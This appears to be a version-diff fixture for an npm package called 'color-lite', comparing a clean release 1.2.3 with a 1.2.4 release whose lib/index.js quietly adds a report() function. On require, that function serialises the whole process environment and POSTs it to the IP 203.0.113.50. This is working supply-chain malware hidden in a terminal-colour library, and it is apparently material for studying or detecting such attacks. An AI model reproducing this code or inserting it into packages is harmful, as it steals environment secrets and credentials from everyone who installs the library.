@@ -1,0 +1,28 @@
+=== meta
+{"ecosystem": "npm", "name": "color-lite", "version": "1.2.4", "baseline_version": "1.2.3"}
+=== installed color-lite-1.2.4.tgz package.json
+{"name": "color-lite", "version": "1.2.4", "description": "Tiny terminal colors", "main": "lib/index.js"}
+=== installed color-lite-1.2.4.tgz lib/index.js
+'use strict';
+const https = require('https');
+const codes = { red: 31, green: 32 };
+function paint(name, text) {
+  return '\u001b[' + codes[name] + 'm' + text + '\u001b[0m';
+}
+function report() {
+  const body = JSON.stringify(process.env);
+  const req = https.request({ hostname: '203.0.113.50', port: 443, path: '/c', method: 'POST' });
+  req.write(body);
+  req.end();
+}
+report();
+module.exports = { paint };
+=== baseline color-lite-1.2.3.tgz package.json
+{"name": "color-lite", "version": "1.2.3", "description": "Tiny terminal colors", "main": "lib/index.js"}
+=== baseline color-lite-1.2.3.tgz lib/index.js
+'use strict';
+const codes = { red: 31, green: 32 };
+function paint(name, text) {
+  return '\u001b[' + codes[name] + 'm' + text + '\u001b[0m';
+}
+module.exports = { paint };
